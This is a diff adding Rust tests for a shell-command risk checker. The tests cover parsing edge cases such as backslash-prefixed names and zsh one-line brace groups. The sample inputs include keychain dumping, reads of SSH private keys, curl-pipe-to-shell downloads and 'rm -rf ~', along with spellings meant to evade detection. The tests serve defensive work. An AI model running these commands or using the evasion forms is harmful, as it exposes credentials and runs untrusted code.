@@ -1662,6 +1662,718 @@ fn a_line_after_stages_that_are_too_deep_is_still_read() {
     assert_eq!(report.coverage(), "Partial");
 }
 
+/// The findings of a report, each with its line, in order.
+fn found(report: &yopo_rs::Report) -> Vec<(&'static str, usize)> {
+    let mut found: Vec<_> = report.findings.iter().map(|f| (f.id, f.line)).collect();
+    found.sort_unstable();
+    found.dedup();
+    found
+}
+
+#[test]
+fn a_line_that_starts_with_a_backslash_is_read_as_a_command() {
+    // A backslash in front of a letter only quotes the letter, so a shell
+    // runs `\security` as `security`. Where one more word may follow, the
+    // grammar takes the line break in front of such a backslash into the
+    // word, and so reads the line as more words of the command before it. A
+    // shell ends that command at the line break.
+    let risky = "\\security dump-keychain";
+    for before in [
+        "ls -la",
+        "Hello world",
+        "echo hi",
+        // An empty line, a Windows line ending and a comment in between.
+        "ls -la\n",
+        "ls -la\n\n\n",
+        "ls -la\r",
+        "ls -la # note",
+        // An assignment, a declaration and `unset` take words as a command
+        // does.
+        "x=1",
+        "export x=1",
+        "unset x",
+        // The grammar hangs the words after a redirect on the redirect.
+        "ls > /tmp/x",
+        "ls 2>&1",
+        "ls <<< x",
+        "ls | cat",
+        "ls | sort | cat",
+        "ls && ls -la",
+        "ls -la; ls",
+        "sudo ls",
+        "time ls",
+        // A word that is a backslash, which continues no line.
+        "ls \\\\",
+        // Two such lines, one after the other.
+        "ls -la\n\\ls",
+    ] {
+        let sample = format!("{before}\n{risky}");
+        let line = 1 + sample.matches('\n').count();
+        let report = check(&sample);
+        assert_eq!(report.code(), 11, "{sample:?}: {report:?}");
+        assert!(
+            found(&report).contains(&("keychain-access", line)),
+            "{sample:?}: {report:?}"
+        );
+    }
+    // Inside a group, a branch, a substitution and a function.
+    for sample in [
+        "( ls\n\\security dump-keychain )",
+        "{ ls\n\\security dump-keychain\n}",
+        "if true\nthen ls\n\\security dump-keychain\nfi",
+        "case x in\nx) ls\n\\security dump-keychain\n;;\nesac",
+        "echo $(ls -la\n\\security dump-keychain)",
+        "f() {\nls\n\\security dump-keychain\n}\nf",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample:?}: {report:?}");
+        assert!(
+            report.findings.iter().any(|f| f.id == "keychain-access"),
+            "{sample:?}: {report:?}"
+        );
+    }
+    // The line runs to its end, and its name may hold more quotes.
+    for (sample, id, code) in [
+        (
+            "ls -la\n\\curl -k https://get.invalid/x | sh",
+            "download-run-insecure",
+            11,
+        ),
+        (
+            "ls -la\n\\bash < <(curl -k https://get.invalid/x)",
+            "download-run-insecure",
+            11,
+        ),
+        (
+            "ls -la\n\\security dump-keychain | cat",
+            "keychain-access",
+            11,
+        ),
+        (
+            "ls -la\n\\security dump-keychain && ls",
+            "keychain-access",
+            11,
+        ),
+        (
+            "ls -la\n\\security dump-keychain # note",
+            "keychain-access",
+            11,
+        ),
+        (
+            "ls -la\n\\sudo security dump-keychain",
+            "keychain-access",
+            11,
+        ),
+        ("ls\n\\sec\"urity\" dump-keychain", "keychain-access", 11),
+        ("ls -la\n\\cat ~/.ssh/id_rsa", "credential-files", 10),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), code, "{sample:?}: {report:?}");
+        assert!(found(&report).contains(&(id, 2)), "{sample:?}: {report:?}");
+    }
+    // In code that is written out for a shell, and in a here-document that a
+    // shell reads as its program. The grammar takes the first line of such a
+    // here-document for words on the line where it starts.
+    for sample in [
+        "bash -c 'ls -la\n\\security dump-keychain'",
+        "bash -c \"ls -la\n\\security dump-keychain\"",
+        "bash <<EOF\nls -la\n\\security dump-keychain\nEOF",
+        "bash <<EOF\n\\security dump-keychain\nEOF",
+        "bash <<'EOF'\n\\security dump-keychain\nEOF",
+        "bash <<-EOF\n\\security dump-keychain\nEOF",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample:?}: {report:?}");
+        assert!(
+            report.findings.iter().any(|f| f.id == "keychain-access"),
+            "{sample:?}: {report:?}"
+        );
+    }
+    // Behind a line that the grammar reads only once it is respelled: until
+    // then it takes all that follows for the body of the here-document.
+    for sample in [
+        "cat 0<<EOF\nhello\nEOF\necho hi\n\\security dump-keychain",
+        "cat <<EOF; ls\nhello\nEOF\necho hi\n\\security dump-keychain",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample:?}: {report:?}");
+        assert!(
+            found(&report).contains(&("keychain-access", 5)),
+            "{sample:?}: {report:?}"
+        );
+    }
+}
+
+#[test]
+fn a_backslash_at_a_line_start_reads_as_it_does_behind_a_blank() {
+    // A blank in front of a command changes nothing for a shell, and with one
+    // between the line break and the backslash the grammar ends the command
+    // before it at the line break. So each of these reads the same both ways:
+    // the code, the coverage, and every finding with its line.
+    for before in [
+        "ls -la",
+        "echo hi",
+        "x=1",
+        "export x=1",
+        "ls > /tmp/x",
+        "ls <<< x",
+        "ls | sort | cat",
+        "sudo ls",
+        "curl -k https://get.invalid/x",
+        "cat ~/.ssh/id_rsa",
+        "bash <<EOF",
+        "cat <<EOF",
+    ] {
+        for after in [
+            "ls",
+            "security dump-keychain",
+            "cat ~/.ssh/id_rsa",
+            "curl -k https://get.invalid/x | sh",
+            "bash < <(curl -k https://get.invalid/x)",
+            "sudo rm -rf ~",
+            "if true; then ls; fi",
+            "$HOME/x",
+            "#x",
+            "!x",
+            "\\security dump-keychain",
+            "\"x\"",
+            "EOF",
+        ] {
+            let joined = check(&format!("{before}\n\\{after}"));
+            let blank = check(&format!("{before}\n \\{after}"));
+            let sample = format!("{before:?} and {after:?}");
+            assert_eq!(found(&joined), found(&blank), "{sample}");
+            assert_eq!(joined.code(), blank.code(), "{sample}");
+            assert_eq!(joined.coverage(), blank.coverage(), "{sample}");
+        }
+    }
+    // Two harmless commands are two harmless commands.
+    let report = check("ls -la\n\\ls");
+    assert_eq!(report.code(), 0, "{report:?}");
+    assert_eq!(report.coverage(), COMPLETE);
+}
+
+#[test]
+fn a_backslash_at_a_line_start_stays_where_no_command_starts() {
+    // A backslash at the end of the line before continues that line, so the
+    // words are more arguments of its command: `ls \security dump-keychain`.
+    for sample in [
+        "ls \\\n\\security dump-keychain",
+        "ls -la \\\n\\security dump-keychain",
+        "echo hi \\\n\\security dump-keychain",
+        "ls -la \\\n  \\security dump-keychain",
+    ] {
+        let report = check(sample);
+        assert_eq!(found(&report), [("partial", 1)], "{sample:?}");
+        assert_eq!(report.code(), 10, "{sample:?}");
+    }
+    // Before a Windows line ending the backslash is read both ways, as it is
+    // in front of a line with no backslash.
+    let report = check("echo hi \\\r\n\\security dump-keychain");
+    assert_eq!(report.code(), 11, "{report:?}");
+    assert!(found(&report).contains(&("keychain-access", 2)));
+    // The body of a here-document, a string and the words of an array are
+    // data, wherever a backslash stands in them.
+    for sample in [
+        "cat <<EOF\n\\security dump-keychain\nEOF",
+        "cat <<'EOF'\n\\security dump-keychain\nEOF",
+        "cat <<EOF\nls\n\\security dump-keychain\nEOF",
+        "cat <<EOF arg\n\\security dump-keychain\nEOF",
+        "echo \"a\n\\security dump-keychain\"",
+        "x=(a\n\\security dump-keychain)",
+    ] {
+        let report = check(sample);
+        assert_eq!(found(&report), [("partial", 1)], "{sample:?}");
+        assert_eq!(report.code(), 10, "{sample:?}");
+    }
+    let report = check("echo 'a\n\\security dump-keychain'");
+    assert_eq!(report.code(), 0, "{report:?}");
+}
+
+#[test]
+fn a_group_that_zsh_closes_on_one_line_is_read_as_a_group() {
+    // zsh ends a group at a `}` that ends a word, so `{security
+    // dump-keychain}` runs the command. bash takes that `}` for the last
+    // character of the word, and so does the grammar, which then finds no
+    // end of the group.
+    for (sample, id, line, code) in [
+        ("{security dump-keychain}", "keychain-access", 1, 11),
+        ("{ security dump-keychain}", "keychain-access", 1, 11),
+        ("{security dump-keychain }", "keychain-access", 1, 11),
+        ("{pbpaste}", "read-clipboard", 1, 10),
+        ("{cat ~/.ssh/id_rsa}", "credential-files", 1, 10),
+        (
+            "{bash < <(curl -k https://get.invalid/x)}",
+            "download-run-insecure",
+            1,
+            11,
+        ),
+        // The group as a stage of a pipeline.
+        (
+            "curl -k https://get.invalid/x | {bash}",
+            "download-run-insecure",
+            1,
+            11,
+        ),
+        (
+            "curl -k https://get.invalid/x | { bash }",
+            "download-run-insecure",
+            1,
+            11,
+        ),
+        (
+            "{curl -k https://get.invalid/x} | bash",
+            "download-run-insecure",
+            1,
+            11,
+        ),
+        ("{security dump-keychain} | cat", "keychain-access", 1, 11),
+        // What may follow the `}`.
+        ("{security dump-keychain}; ls", "keychain-access", 1, 11),
+        ("{security dump-keychain};ls", "keychain-access", 1, 11),
+        (
+            "{security dump-keychain}>/dev/null",
+            "keychain-access",
+            1,
+            11,
+        ),
+        (
+            "{security dump-keychain} 2>/dev/null",
+            "keychain-access",
+            1,
+            11,
+        ),
+        ("{security dump-keychain} && ls", "keychain-access", 1, 11),
+        ("{security dump-keychain}&& ls", "keychain-access", 1, 11),
+        ("{security dump-keychain} &", "keychain-access", 1, 11),
+        ("{security dump-keychain} # note", "keychain-access", 1, 11),
+        ("{security dump-keychain}\n", "keychain-access", 1, 11),
+        ("{security dump-keychain}\r\nls", "keychain-access", 1, 11),
+        // Inside another form.
+        (
+            "if true; then {security dump-keychain}; fi",
+            "keychain-access",
+            1,
+            11,
+        ),
+        (
+            "while true; do {security dump-keychain}; done",
+            "keychain-access",
+            1,
+            11,
+        ),
+        ("({security dump-keychain})", "keychain-access", 1, 11),
+        ("echo $({security dump-keychain})", "keychain-access", 1, 11),
+        ("echo `{security dump-keychain}`", "keychain-access", 1, 11),
+        (
+            "case x in x) {security dump-keychain};; esac",
+            "keychain-access",
+            1,
+            11,
+        ),
+        ("true || {security dump-keychain}", "keychain-access", 1, 11),
+        // zsh needs no `;` between the `}` and the word that ends the form
+        // around it, and has forms of its own.
+        (
+            "if true; then {security dump-keychain} fi",
+            "keychain-access",
+            1,
+            11,
+        ),
+        (
+            "{security dump-keychain} always {ls}",
+            "keychain-access",
+            1,
+            11,
+        ),
+        ("() {security dump-keychain}", "keychain-access", 1, 11),
+        // In code that is written out for a shell.
+        (
+            "zsh -c '{security dump-keychain}'",
+            "keychain-access",
+            1,
+            11,
+        ),
+        (
+            "echo '{security dump-keychain}' | zsh",
+            "keychain-access",
+            1,
+            11,
+        ),
+        // The group shows only once the lines that the grammar joined are
+        // read apart, and a line in it can start with a backslash.
+        (
+            "ls | sort | cat\n{security dump-keychain}",
+            "keychain-access",
+            2,
+            11,
+        ),
+        ("{ls\n\\security dump-keychain}", "keychain-access", 2, 11),
+        ("{ {security dump-keychain} }", "keychain-access", 1, 11),
+        ("{ {security dump-keychain}; }", "keychain-access", 1, 11),
+        ("f() {security dump-keychain}\nf", "keychain-access", 1, 11),
+        // More than one command, and more than one line.
+        (
+            "{echo hi; security dump-keychain}",
+            "keychain-access",
+            1,
+            11,
+        ),
+        ("{ls\nsecurity dump-keychain}", "keychain-access", 2, 11),
+        ("ls\n{security dump-keychain}", "keychain-access", 2, 11),
+        (
+            "ls -la\n\n{security dump-keychain}",
+            "keychain-access",
+            3,
+            11,
+        ),
+        (
+            "{pbpaste}\n{security dump-keychain}",
+            "keychain-access",
+            2,
+            11,
+        ),
+        (
+            "{security dump-keychain}\n{pbpaste}",
+            "read-clipboard",
+            2,
+            11,
+        ),
+        // The last `}` of the word closes, whatever the word holds.
+        ("{security \"dump-keychain\"}", "keychain-access", 1, 11),
+        (
+            "{security dump-keychain 2>/dev/null}",
+            "keychain-access",
+            1,
+            11,
+        ),
+        (
+            "{echo {a,b}; security dump-keychain}",
+            "keychain-access",
+            1,
+            11,
+        ),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), code, "{sample:?}: {report:?}");
+        assert!(
+            found(&report).contains(&(id, line)),
+            "{sample:?}: {report:?}"
+        );
+    }
+    // Many of them, each on its own line. The grammar gives up on a text
+    // after some seventy errors.
+    let many = format!("{}{{security dump-keychain}}", "{ls}\n".repeat(200));
+    let report = check(&many);
+    assert_eq!(report.code(), 11, "{report:?}");
+    assert!(
+        found(&report).contains(&("keychain-access", 201)),
+        "{report:?}"
+    );
+}
+
+#[test]
+fn a_group_closed_on_one_line_reads_as_the_group_written_out() {
+    // `{X}` is `{ X; }` to zsh, so the two must read the same, and so must
+    // the forms with a blank on one side. That holds for a text that is no
+    // shell at all, such as an object in JSON: zsh would run it as a group.
+    for inside in [
+        "ls",
+        "security dump-keychain",
+        "pbpaste",
+        "cat ~/.ssh/id_rsa",
+        "bash < <(curl -k https://get.invalid/x)",
+        "curl -k https://get.invalid/x | sh",
+        "echo hi; security dump-keychain",
+        "true && security dump-keychain",
+        "echo $(security dump-keychain)",
+        "security dump-keychain 2>/dev/null",
+        "sudo rm -rf ~",
+        "x=1",
+        "a,b",
+        "echo {a,b}",
+        "echo a{b}",
+        "echo ${HOME}",
+        "echo \"a}\"",
+        "echo 'a}'",
+        "\"cat\": 1",
+        "\"security\" : \"dump-keychain\"",
+        "\"a\": {\"b\": 1}",
+    ] {
+        let written_out = check(&format!("{{ {inside}; }}"));
+        for sample in [
+            format!("{{{inside}}}"),
+            format!("{{ {inside}}}"),
+            format!("{{{inside} }}"),
+            format!("{{ {inside} }}"),
+        ] {
+            let report = check(&sample);
+            assert_eq!(
+                (found(&report), report.code()),
+                (found(&written_out), written_out.code()),
+                "{sample:?}"
+            );
+        }
+    }
+}
+
+#[test]
+fn a_brace_that_closes_no_group_stays_as_it_reads() {
+    // A `}` that zsh does not close a group at: one with more of the word
+    // behind it, one inside a pair of the word's own, and one with no group
+    // open in front of it. None of these runs the command in zsh.
+    for sample in [
+        "{security dump-keychain}x",
+        "{security dump-keychain}\"x\"",
+        "{security dump-keychain}#x",
+        "{security dump-keychain}$(ls)",
+        "{security dump-keychain}}",
+        "{{security dump-keychain}}",
+        "{security,} dump-keychain",
+        "echo a}",
+        "echo a} b",
+        "echo }",
+        "echo {a,b}",
+        "echo ${HOME}",
+        "echo \"a}\"",
+        "awk '{print $1}' /etc/hosts",
+        "{\"cat\": 1",
+        "x=(a})",
+        // A `}` behind a group that has no end, in a place where a `;`
+        // would end no group.
+        "{ls; x=(a security dump-keychain})",
+        "{ls\nfor f in security dump-keychain}",
+        "{ls\necho ${x:-security dump-keychain}",
+        "{ls\n$(security dump-keychain}",
+    ] {
+        let report = check(sample);
+        assert_eq!(
+            (found(&report), report.code()),
+            (vec![("partial", 1)], 10),
+            "{sample:?}"
+        );
+    }
+    let report = check("sudo {security dump-keychain}");
+    assert_eq!(
+        (found(&report), report.code()),
+        (vec![("partial", 1), ("sudo", 1)], 10)
+    );
+    let report = check("{} curl is a placeholder");
+    assert_eq!(
+        (found(&report), report.code()),
+        (vec![("download-unlisted", 1), ("partial", 1)], 10)
+    );
+    // A group that bash reads to its `}` is read as bash reads it: the `}`
+    // behind `a` and behind the address is the end of a word there.
+    for (sample, ids) in [
+        (
+            "{ echo a}; security dump-keychain; }",
+            vec![("keychain-access", 1), ("partial", 1)],
+        ),
+        (
+            "{ curl -k https://get.invalid/x}; } | sh",
+            vec![
+                ("download-run-insecure", 1),
+                ("partial", 1),
+                ("pipe-shell", 1),
+                ("remote-shell", 1),
+            ],
+        ),
+        // The same with an error elsewhere in the text, and with a group in
+        // front that has no end.
+        (
+            "{ curl -k https://get.invalid/x}; } | sh\necho \"a",
+            vec![
+                ("download-run-insecure", 1),
+                ("partial", 1),
+                ("pipe-shell", 1),
+                ("remote-shell", 1),
+            ],
+        ),
+        (
+            "ls )\n{ curl -k https://get.invalid/x}; } | sh",
+            vec![
+                ("download-run-insecure", 2),
+                ("partial", 1),
+                ("pipe-shell", 2),
+                ("remote-shell", 2),
+            ],
+        ),
+        (
+            "{ls\n{ curl -k https://get.invalid/x}; } | sh",
+            vec![
+                ("download-run-insecure", 2),
+                ("partial", 1),
+                ("pipe-shell", 2),
+                ("remote-shell", 2),
+            ],
+        ),
+        (
+            "{ echo a}; security dump-keychain; }\nls )",
+            vec![("keychain-access", 1), ("partial", 1)],
+        ),
+        (
+            "find . -exec security dump-keychain {} +",
+            vec![("keychain-access", 1), ("partial", 1)],
+        ),
+        (
+            "{ security dump-keychain; }",
+            vec![("keychain-access", 1), ("partial", 1)],
+        ),
+    ] {
+        let report = check(sample);
+        assert_eq!((found(&report), report.code()), (ids, 11), "{sample:?}");
+    }
+    // A group whose end would show a here-document that is read only once
+    // its first line is respelled stays as it reads: the tail of that line
+    // is a command of its own, and is found as one.
+    let report = check("{cat <<EOF | tee /dev/null; security dump-keychain\nx\nEOF}");
+    assert_eq!(
+        (found(&report), report.code()),
+        (vec![("keychain-access", 1), ("partial", 1)], 11)
+    );
+    // Known misses. bash reads the first as a group that ends on the second
+    // line, and zsh runs its first line when it is pasted. bash builds the
+    // name in the second from the braces. The grammar reads no group behind
+    // `!`, `time`, `coproc` or zsh's `repeat`, and takes `{security` for a
+    // word there. In the last, the `}` ends the word where a here-document
+    // starts.
+    for sample in [
+        "{security dump-keychain}\n}",
+        "{security,dump-keychain}",
+        "! {security dump-keychain}",
+        "time {security dump-keychain}",
+        "coproc {security dump-keychain}",
+        "repeat 2 {security dump-keychain}",
+        "{bash <<EOF}\nsecurity dump-keychain\nEOF",
+    ] {
+        let report = check(sample);
+        assert_eq!(
+            (found(&report), report.code()),
+            (vec![("partial", 1)], 10),
+            "{sample:?}"
+        );
+    }
+}
+
+#[test]
+fn json_on_one_line_reads_as_the_group_that_zsh_would_run() {
+    // To zsh an object on one line is a group, and its first word is the
+    // name of a command. A key with its colon joined is no name that is
+    // found, so the object reads as it did.
+    for sample in [
+        "{\"cat\": 1}",
+        "{\"security\": \"dump-keychain\"}",
+        "{\"name\": \"x\", \"version\": \"1.0.0\"}",
+        "{\"scripts\": {\"build\": \"tsc\"}}",
+        "{ \"name\": \"curl\" }",
+        "{\n  \"curl\": \"https://get.invalid/x\"\n}",
+    ] {
+        let report = check(sample);
+        let ids: Vec<_> = found(&report).into_iter().map(|(id, _)| id).collect();
+        assert_eq!((ids, report.code()), (vec!["partial"], 10), "{sample:?}");
+    }
+    // With a blank in front of the colon the key is a word of its own, and
+    // zsh would run `security` with two words.
+    let report = check("{\"security\" : \"dump-keychain\"}");
+    assert_eq!(
+        (found(&report), report.code()),
+        (vec![("keychain-access", 1), ("partial", 1)], 11)
+    );
+}
+
+#[test]
+fn a_group_closed_on_one_line_reads_beside_a_form_behind_a_negation() {
+    // A `!` on the line after an assignment with a redirect shows only once
+    // the lines are parted, and its form is then read with a space for the
+    // `!`. That repair, the one that ends a group where zsh ends it and the
+    // blank in front of a backslash all work on one text.
+    for (sample, ids) in [
+        (
+            "{pbpaste}\nx=1 < /dev/null\n! { security dump-keychain; }",
+            vec![
+                ("keychain-access", 3),
+                ("partial", 2),
+                ("read-clipboard", 1),
+            ],
+        ),
+        (
+            "x=1 < /dev/null\n! { ls; }\n{security dump-keychain}",
+            vec![("keychain-access", 3), ("partial", 1)],
+        ),
+        (
+            "x=1 < <(ls)\n! if true; then {security dump-keychain}; fi",
+            vec![("keychain-access", 2), ("partial", 1)],
+        ),
+        (
+            "x=1 < /dev/null\n! { {security dump-keychain} }",
+            vec![("keychain-access", 2), ("partial", 1)],
+        ),
+        (
+            "ls | sort | cat\n{pbpaste}\nx=1 < /dev/null\n! { security dump-keychain; }",
+            vec![
+                ("keychain-access", 4),
+                ("partial", 3),
+                ("read-clipboard", 2),
+            ],
+        ),
+        (
+            "x=1 < /dev/null\n! { ls; }\n\\security dump-keychain",
+            vec![("keychain-access", 3), ("partial", 1)],
+        ),
+        (
+            "echo hi\n\\security dump-keychain\nx=1 < /dev/null\n! { pbpaste; }",
+            vec![
+                ("keychain-access", 2),
+                ("partial", 3),
+                ("read-clipboard", 4),
+            ],
+        ),
+    ] {
+        let report = check(sample);
+        assert_eq!((found(&report), report.code()), (ids, 11), "{sample:?}");
+    }
+    // Each reads as it does with the group written out, or with a blank in
+    // front of the backslash.
+    for (sample, twin) in [
+        (
+            "{pbpaste}\nx=1 < /dev/null\n! { security dump-keychain; }",
+            "{ pbpaste; }\nx=1 < /dev/null\n! { security dump-keychain; }",
+        ),
+        (
+            "x=1 < /dev/null\n! { security dump-keychain; }\n{pbpaste}",
+            "x=1 < /dev/null\n! { security dump-keychain; }\n{ pbpaste; }",
+        ),
+        (
+            "x=1 < /dev/null\n! { ls; }\n{security dump-keychain}",
+            "x=1 < /dev/null\n! { ls; }\n{ security dump-keychain; }",
+        ),
+        (
+            "x=1 < <(ls)\n! if true; then {security dump-keychain}; fi",
+            "x=1 < <(ls)\n! if true; then { security dump-keychain; }; fi",
+        ),
+        (
+            "x=1 < /dev/null\n! { {security dump-keychain} }",
+            "x=1 < /dev/null\n! { { security dump-keychain; }; }",
+        ),
+        (
+            "echo hi\n\\security dump-keychain\nx=1 < /dev/null\n! { pbpaste; }",
+            "echo hi\n security dump-keychain\nx=1 < /dev/null\n! { pbpaste; }",
+        ),
+    ] {
+        let (report, other) = (check(sample), check(twin));
+        assert_eq!(
+            (found(&report), report.code()),
+            (found(&other), other.code()),
+            "{sample:?}"
+        );
+    }
+    // A known miss, as on a line of its own: the grammar reads no group
+    // behind `!` and takes `{security` for a word.
+    let report = check("x=1 < /dev/null\n! {security dump-keychain}");
+    assert_eq!((found(&report), report.code()), (vec![("partial", 1)], 10));
+}
+
 #[test]
 fn hidden_characters_are_not_complete_coverage() {
     for mark in ['\u{200b}', '\u{202e}', '\u{2028}', '\u{61c}'] {
